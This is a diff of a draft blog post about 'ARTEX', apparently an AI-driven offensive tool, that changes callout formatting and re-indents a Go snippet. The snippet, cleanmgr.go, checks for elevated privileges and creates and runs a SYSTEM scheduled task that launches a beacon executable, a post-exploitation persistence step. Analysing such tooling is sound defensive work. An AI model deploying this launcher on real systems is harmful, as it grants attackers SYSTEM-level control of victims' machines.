@@ -14,9 +14,9 @@ draft: true
 
 When ARTEX hit the interwebs the industry seemed to be split in two.
 
->[!note] Group A: The AI-pocalypse is here, full compromise in less than three hours, the world is cooked.
-
->[!note] Group B: This is nothing new, we have gone through this with Metasploit, and Sliver, and Cobalt Strike getting into the hands of the adversary.
+>**Group A**: The AI-pocalypse is here, full compromise in less than three hours, the world is cooked.
+>
+>**Group B**: This is nothing new, we have gone through this with Metasploit, and Sliver, and Cobalt Strike getting into the hands of the adversary.
 
 I'm a Group B person.  I think the technique is cool, but in the same way Metasploit didn't magically make people super hackers, Artex isn't making AI into super hackers.  However, they are operating at a speed that we haven't seen before, and that is where it is catching people off guard.
 
@@ -218,20 +218,20 @@ Source (`cleanmgr.go`):
 package main
 
 import (
-	"os"
-	"os/exec"
+    "os"
+    "os/exec"
 )
 
 func main() {
-	// proof of elevated execution
-	whoami, _ := exec.Command(`C:\Windows\System32\cmd.exe`, "/c", "whoami /priv").CombinedOutput()
-	_ = os.WriteFile(`C:\Users\SOCRadar\Downloads\elev_proof.txt`, whoami, 0644)
+    // proof of elevated execution
+    whoami, _ := exec.Command(`C:\Windows\System32\cmd.exe`, "/c", "whoami /priv").CombinedOutput()
+    _ = os.WriteFile(`C:\Users\SOCRadar\Downloads\elev_proof.txt`, whoami, 0644)
 
-	// create + immediately run a SYSTEM scheduled task that launches the beacon
-	_ = exec.Command(`C:\Windows\System32\schtasks.exe`, "/create", "/tn", "axsys",
-		"/tr", `C:\Users\SOCRadar\Downloads\support_beacon.exe`, "/sc", "once", "/st", "00:00",
-		"/ru", "SYSTEM", "/rl", "HIGHEST", "/f").Run()
-	_ = exec.Command(`C:\Windows\System32\schtasks.exe`, "/run", "/tn", "axsys").Run()
+    // create + immediately run a SYSTEM scheduled task that launches the beacon
+    _ = exec.Command(`C:\Windows\System32\schtasks.exe`, "/create", "/tn", "axsys",
+    "/tr", `C:\Users\SOCRadar\Downloads\support_beacon.exe`, "/sc", "once", "/st", "00:00",
+    "/ru", "SYSTEM", "/rl", "HIGHEST", "/f").Run()
+    _ = exec.Command(`C:\Windows\System32\schtasks.exe`, "/run", "/tn", "axsys").Run()
 }
 ```
 
